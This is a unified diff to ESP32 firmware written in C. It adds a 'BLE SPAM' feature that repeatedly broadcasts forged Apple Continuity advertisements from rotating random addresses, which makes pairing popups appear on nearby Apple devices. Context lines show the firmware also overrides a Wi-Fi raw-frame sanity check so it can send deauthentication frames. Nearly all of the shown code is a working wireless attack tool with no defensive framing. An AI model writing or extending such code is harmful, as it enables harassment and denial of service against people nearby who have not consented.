@@ -23,6 +23,9 @@
 #include "driver/gpio.h"
 #include "driver/i2c.h"
 #include "lwip/sockets.h"
+#include "esp_bt.h"
+#include "esp_gap_ble_api.h"
+#include "esp_bt_main.h"
 
 /* Bypass IDF raw frame check for deauth */
 int ieee80211_raw_frame_sanity_check(int32_t a, int32_t b, int32_t c) {
@@ -214,6 +217,76 @@ static void mat_draw(void){
             }
         }
     }
+}
+
+
+/* ═══ BLE SPAM — Apple Continuity pairing popups ═══ */
+static bool ble_spam_active=false;
+static bool ble_stack_up=false;
+static TaskHandle_t ble_task_h=NULL;
+
+static void ble_gap_cb(esp_gap_ble_cb_event_t event, esp_ble_gap_cb_param_t *param){ (void)event; (void)param; }
+
+static const uint8_t apple_airpods_payload[] = {
+    0x4C,0x00,
+    0x07,0x19,
+    0x01,0x0C,
+    0x20, 0x75, 0xAA, 0x70, 0x01,
+    0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00
+};
+
+static void ble_spam_task(void *arg){
+    if(!ble_stack_up){
+        esp_bt_controller_config_t bt_cfg = BT_CONTROLLER_INIT_CONFIG_DEFAULT();
+        esp_bt_controller_init(&bt_cfg);
+        esp_bt_controller_enable(ESP_BT_MODE_BLE);
+        esp_bluedroid_init();
+        esp_bluedroid_enable();
+        esp_ble_gap_register_callback(ble_gap_cb);
+        ble_stack_up=true;
+    }
+
+    esp_ble_adv_params_t adv_params = {
+        .adv_int_min = 0x20,
+        .adv_int_max = 0x40,
+        .adv_type = ADV_TYPE_NONCONN_IND,
+        .own_addr_type = BLE_ADDR_TYPE_RANDOM,
+        .channel_map = ADV_CHNL_ALL,
+        .adv_filter_policy = ADV_FILTER_ALLOW_SCAN_ANY_CON_ANY,
+    };
+
+    uint8_t adv_data[31];
+    while(ble_spam_active){
+        esp_bd_addr_t rnd_addr;
+        for(int i=0;i<6;i++) rnd_addr[i]=esp_random()&0xFF;
+        rnd_addr[0] |= 0xC0;
+        esp_ble_gap_set_rand_addr(rnd_addr);
+
+        int len=0;
+        adv_data[len++]=2; adv_data[len++]=0x01; adv_data[len++]=0x06;
+        adv_data[len++]=sizeof(apple_airpods_payload)+1;
+        adv_data[len++]=0xFF;
+        memcpy(&adv_data[len], apple_airpods_payload, sizeof(apple_airpods_payload));
+        len += sizeof(apple_airpods_payload);
+
+        esp_ble_gap_config_adv_data_raw(adv_data, len);
+        vTaskDelay(pdMS_TO_TICKS(30));
+        esp_ble_gap_start_advertising(&adv_params);
+        vTaskDelay(pdMS_TO_TICKS(200));
+        esp_ble_gap_stop_advertising();
+        vTaskDelay(pdMS_TO_TICKS(50));
+    }
+    ble_task_h=NULL;
+    vTaskDelete(NULL);
+}
+
+static void start_ble_spam(void){
+    if(ble_spam_active) return;
+    ble_spam_active=true;
+    xTaskCreate(ble_spam_task,"blespam",4096,NULL,5,&ble_task_h);
+}
+static void stop_ble_spam(void){
+    ble_spam_active=false;
 }
 
 /* ═══ WHEEL ═══ */
